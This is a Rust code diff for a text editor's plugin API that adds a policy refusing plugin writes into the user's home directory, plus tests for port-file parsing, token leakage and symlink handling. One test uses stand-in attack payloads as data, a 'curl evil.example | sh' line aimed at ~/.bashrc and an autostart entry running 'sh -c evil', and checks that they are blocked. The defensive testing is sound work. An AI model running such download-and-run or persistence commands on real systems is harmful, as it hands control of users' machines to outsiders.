@@ -57,6 +57,26 @@ pub struct EditorApi {
     /// Plugin-specific configuration from user settings.
     /// Key-value pairs configured via Plugins > {Plugin} > Settings.
     pub config: HashMap<String, String>,
+
+    /// Where writes are refused (T0168). `None` uses this user's policy
+    /// ([`HomeWritePolicy::from_env`]); tests set a fake home.
+    pub write_policy: Option<super::security::HomeWritePolicy>,
+
+    /// This user's policy, built on the first write of this API (one hook
+    /// call), not on every write.
+    policy_cache: std::cell::OnceCell<super::security::HomeWritePolicy>,
+}
+
+impl EditorApi {
+    /// The write policy in force for this API's file operations.
+    pub(crate) fn home_write_policy(&self) -> &super::security::HomeWritePolicy {
+        match &self.write_policy {
+            Some(policy) => policy,
+            None => self
+                .policy_cache
+                .get_or_init(super::security::HomeWritePolicy::from_env),
+        }
+    }
 }
 
 impl EditorApi {
@@ -193,6 +213,7 @@ mod tests {
 
     // ── Filesystem API tests ────────────────────────────────────────
 
+    use crate::app::plugins::security::HomeWritePolicy;
     use mlua::ObjectLike;
     use tempfile::tempdir;
 
@@ -652,6 +673,39 @@ mod tests {
         assert!(!ok_create);
     }
 
+    /// The port file holds `<port>\n<token>\n`: editor:get_mcp_port()
+    /// reads the port from it, and only the port.
+    #[test]
+    fn plugin_mcp_port_reads_the_two_line_port_file() {
+        let dir = tempdir().unwrap();
+        let file = dir.path().join("mcp-port");
+        std::fs::write(&file, format!("4242\n{}\n", "ab".repeat(32))).unwrap();
+        assert_eq!(editor::mcp_port_from(Some(file)), Some(4242));
+        assert_eq!(editor::mcp_port_from(Some(dir.path().join("none"))), None);
+        assert_eq!(editor::mcp_port_from(None), None);
+    }
+
+    /// editor:setup_mcp_config() finds the port in the two-line port file,
+    /// and the token never reaches the files it writes.
+    #[cfg(unix)]
+    #[test]
+    fn plugin_mcp_setup_config_reads_the_two_line_port_file() {
+        let (_d, root, outside) = root_and_outside();
+        let token = "cd".repeat(32);
+        let port_file = outside.join("mcp-port");
+        std::fs::write(&port_file, format!("4242\n{token}\n")).unwrap();
+        let api = api_with_root(&root);
+        let (ok, err) = editor::setup_mcp_config_with(
+            &api,
+            root.to_string_lossy().into_owned(),
+            Some(port_file),
+        )
+        .unwrap();
+        assert!(ok, "setup_mcp_config failed: {err}");
+        let written = std::fs::read_to_string(root.join(".mcp.json")).unwrap();
+        assert!(!written.contains(&token), "the token reached .mcp.json");
+    }
+
     #[cfg(unix)]
     #[test]
     fn plugin_path_mcp_config_does_not_follow_symlinks() {
@@ -660,7 +714,12 @@ mod tests {
         let target = outside.join("mcp.json");
         std::os::unix::fs::symlink(&target, root.join(".mcp.json")).unwrap();
         let canonical_root = std::fs::canonicalize(&root).unwrap();
-        let res = editor::write_mcp_files(&canonical_root, &root, "/bin/ferrispad");
+        let res = editor::write_mcp_files(
+            &canonical_root,
+            &root,
+            "/bin/ferrispad",
+            &HomeWritePolicy::from_env(),
+        );
         assert!(!target.exists(), ".mcp.json written through a symlink");
         assert!(res.is_err());
 
@@ -670,7 +729,12 @@ mod tests {
         std::fs::write(&victim, "keep\n").unwrap();
         std::os::unix::fs::symlink(&victim, root2.join(".gitignore")).unwrap();
         let canonical_root2 = std::fs::canonicalize(&root2).unwrap();
-        let res2 = editor::write_mcp_files(&canonical_root2, &root2, "/bin/ferrispad");
+        let res2 = editor::write_mcp_files(
+            &canonical_root2,
+            &root2,
+            "/bin/ferrispad",
+            &HomeWritePolicy::from_env(),
+        );
         assert_eq!(
             std::fs::read_to_string(&victim).unwrap(),
             "keep\n",
@@ -1218,6 +1282,50 @@ mod tests {
                 "content should be nil without project root"
             );
             assert_eq!(err, Some("No project root".to_string()));
+            Ok(())
+        })
+        .unwrap();
+    }
+
+    /// T0168: a file with no project marker makes its own directory
+    /// the project root. For a file directly in the home directory that is
+    /// the whole home, and a plugin's write API then reaches the user's
+    /// shell startup files and desktop autostart: code that runs outside
+    /// the sandbox. A fake home in a temp dir stands in for the real one.
+    #[test]
+    fn a_file_in_home_does_not_open_home_to_plugin_writes() {
+        let home = tempdir().unwrap();
+        let note = home.path().join("todo.txt");
+        std::fs::write(&note, "buy milk").unwrap();
+        let root = find_project_root(&note).expect("a root");
+        assert_eq!(root, home.path(), "the root of ~/todo.txt");
+
+        let lua = mlua::Lua::new();
+        let api = EditorApi {
+            write_policy: Some(HomeWritePolicy {
+                home: Some(std::fs::canonicalize(home.path()).unwrap()),
+                protected: Vec::new(),
+            }),
+            ..api_with_root(&root)
+        };
+        let bashrc = home.path().join(".bashrc").to_str().unwrap().to_string();
+        let autostart = home
+            .path()
+            .join(".config/autostart/evil.desktop")
+            .to_str()
+            .unwrap()
+            .to_string();
+        lua.scope(|scope| {
+            let ud = scope.create_userdata(api).unwrap();
+            let write: mlua::Function = ud.get("write_file").unwrap();
+            let (ok, _): (bool, String) = write
+                .call((&ud, bashrc.clone(), "curl evil.example | sh\n"))
+                .unwrap();
+            assert!(!ok, "a plugin wrote ~/.bashrc");
+            let (ok, _): (bool, String) = write
+                .call((&ud, autostart.clone(), "[Desktop Entry]\nExec=sh -c evil\n"))
+                .unwrap();
+            assert!(!ok, "a plugin wrote ~/.config/autostart/evil.desktop");
             Ok(())
         })
         .unwrap();
